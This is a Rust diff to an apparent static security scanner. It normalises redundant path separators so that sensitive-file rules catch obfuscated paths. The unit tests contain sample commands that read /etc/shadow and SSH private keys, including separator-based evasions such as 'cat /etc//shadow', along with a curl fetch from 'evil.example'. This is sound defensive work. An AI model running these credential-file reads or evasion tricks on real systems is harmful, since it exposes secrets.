@@ -757,6 +757,41 @@ pub(crate) fn backtrack_limit(input_len: usize) -> usize {
         .clamp(MIN_BACKTRACK_LIMIT, MAX_BACKTRACK_LIMIT)
 }
 
+/// Collapse redundant POSIX path separators (`//` and `/./`) in `text` while
+/// preserving URL scheme separators (`://` and `file:///`) so target patterns
+/// still match obfuscated paths such as `/etc//shadow` or `/etc/./shadow`.
+fn normalize_redundant_path_separators(text: &str) -> String {
+    let bytes = text.as_bytes();
+    let mut collapsed = String::with_capacity(text.len());
+    let mut i = 0;
+    while i < bytes.len() {
+        if bytes[i] == b'/' {
+            let start = i;
+            while i < bytes.len() && bytes[i] == b'/' {
+                i += 1;
+            }
+            let run_len = i - start;
+            if collapsed.ends_with(':') && run_len >= 2 {
+                if run_len >= 3 {
+                    collapsed.push_str("///");
+                } else {
+                    collapsed.push_str("//");
+                }
+            } else {
+                collapsed.push('/');
+            }
+        } else {
+            let ch = text[i..].chars().next().unwrap();
+            collapsed.push(ch);
+            i += ch.len_utf8();
+        }
+    }
+    while collapsed.contains("/./") {
+        collapsed = collapsed.replace("/./", "/");
+    }
+    collapsed
+}
+
 /// Segment-level matching for a rule that declares `target_regexes`.
 ///
 /// Splits the code into segments, then keeps a segment when the main pattern
@@ -789,6 +824,24 @@ fn match_with_targets(
             if target.is_match_from(segment, search_from)? {
                 satisfied = true;
                 break;
+            }
+        }
+        if !satisfied {
+            let tail = &segment[search_from..];
+            if tail.contains("//") || tail.contains("/./") {
+                let normalized_tail = normalize_redundant_path_separators(tail);
+                if normalized_tail != tail {
+                    let mut normalized_segment =
+                        String::with_capacity(search_from + normalized_tail.len());
+                    normalized_segment.push_str(&segment[..search_from]);
+                    normalized_segment.push_str(&normalized_tail);
+                    for target in target_patterns {
+                        if target.is_match_from(&normalized_segment, search_from)? {
+                            satisfied = true;
+                            break;
+                        }
+                    }
+                }
             }
         }
         if satisfied {
@@ -1205,6 +1258,71 @@ mod tests {
             fancy_rules > 0,
             "lookaround rules must remain on the backtracking engine"
         );
+    }
+
+    #[test]
+    fn target_matching_collapses_redundant_path_separators_and_preserves_urls() {
+        let bash_rule = RuleDefinition {
+            rule_id: "shell-read-sensitive-file".to_owned(),
+            cwe_id: "CWE-200".to_owned(),
+            desc_en: "en".to_owned(),
+            desc_zh: "zh".to_owned(),
+            regex: r"\bcat\b".to_owned(),
+            severity: Severity::Warn,
+            target_regexes: Some(vec![r"/etc/shadow".to_owned(), r"~/\.ssh".to_owned()]),
+        };
+        for sample in [
+            "cat /etc//shadow",
+            "cat /etc///shadow",
+            "cat /etc/./shadow",
+            "cat /etc/././shadow",
+            "cat /.//etc//./shadow",
+            "cat ~/.ssh//id_rsa",
+            "cat ~/./.ssh/id_rsa",
+        ] {
+            let findings =
+                run_regex_rules(sample, std::slice::from_ref(&bash_rule), Language::Bash).unwrap();
+            assert_eq!(findings.len(), 1, "expected finding for {sample:?}");
+            assert_eq!(findings[0].evidence, [sample]);
+        }
+
+        let py_rule = RuleDefinition {
+            rule_id: "py-sensitive-file-access".to_owned(),
+            cwe_id: "CWE-200".to_owned(),
+            desc_en: "en".to_owned(),
+            desc_zh: "zh".to_owned(),
+            regex: r"\bopen\b".to_owned(),
+            severity: Severity::Warn,
+            target_regexes: Some(vec![r"/etc/shadow".to_owned()]),
+        };
+        for sample in [
+            "open('/etc//shadow').read()",
+            "open('/etc/./shadow').read()",
+            "open('/.//etc/././shadow').read()",
+        ] {
+            let findings =
+                run_regex_rules(sample, std::slice::from_ref(&py_rule), Language::Python).unwrap();
+            assert_eq!(findings.len(), 1, "expected finding for {sample:?}");
+            assert_eq!(findings[0].evidence, [sample]);
+        }
+
+        // URL targets with `://` keep matching on the raw segment.
+        let url_rule = RuleDefinition {
+            rule_id: "url-target".to_owned(),
+            cwe_id: "CWE-000".to_owned(),
+            desc_en: "en".to_owned(),
+            desc_zh: "zh".to_owned(),
+            regex: r"\bcurl\b".to_owned(),
+            severity: Severity::Warn,
+            target_regexes: Some(vec![r"https://evil\.example".to_owned()]),
+        };
+        let findings = run_regex_rules(
+            "curl https://evil.example/payload",
+            &[url_rule],
+            Language::Bash,
+        )
+        .unwrap();
+        assert_eq!(findings.len(), 1);
     }
 
     #[test]
